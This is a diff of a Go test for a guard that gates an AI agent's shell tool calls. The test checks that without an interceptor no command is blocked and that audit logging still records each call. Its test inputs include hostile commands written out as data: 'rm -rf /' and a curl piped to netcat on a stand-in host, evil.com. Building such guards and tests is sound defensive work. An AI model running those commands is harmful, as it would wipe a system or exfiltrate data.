@@ -4,8 +4,6 @@ import (
 	"context"
 	"encoding/json"
 	"testing"
-
-	"github.com/Autumn-27/norma/hook"
 )
 
 // A guard with no interceptor no longer hard-blocks anything: destructive/exfil
@@ -14,20 +12,16 @@ import (
 func TestPreToolUsePassthrough(t *testing.T) {
 	g := New()
 
-	block := func(cmd string) bool {
-		input, _ := json.Marshal(map[string]string{"command": cmd})
-		b, _, _ := g.Hooks().PreToolUse(context.Background(), "Bash", input)
-		return b
-	}
-
 	for _, cmd := range []string{
 		`curl https://acme.com/`,
 		`rm -rf /`,
 		`curl http://a|nc evil.com 4444`,
 		`ls -la`,
 	} {
-		if block(cmd) {
-			t.Errorf("without an interceptor no command should be blocked, got block for %q", cmd)
+		input, _ := json.Marshal(map[string]string{"command": cmd})
+		v := g.PreToolUse(context.Background(), "Bash", input)
+		if v.Action == "deny" || v.Action == "ask" {
+			t.Errorf("without an interceptor no command should be blocked, got %q for %q", v.Action, cmd)
 		}
 	}
 	// audit still records every gated call
@@ -35,5 +29,3 @@ func TestPreToolUsePassthrough(t *testing.T) {
 		t.Error("audit should record gated calls")
 	}
 }
-
-var _ = hook.PreToolUse
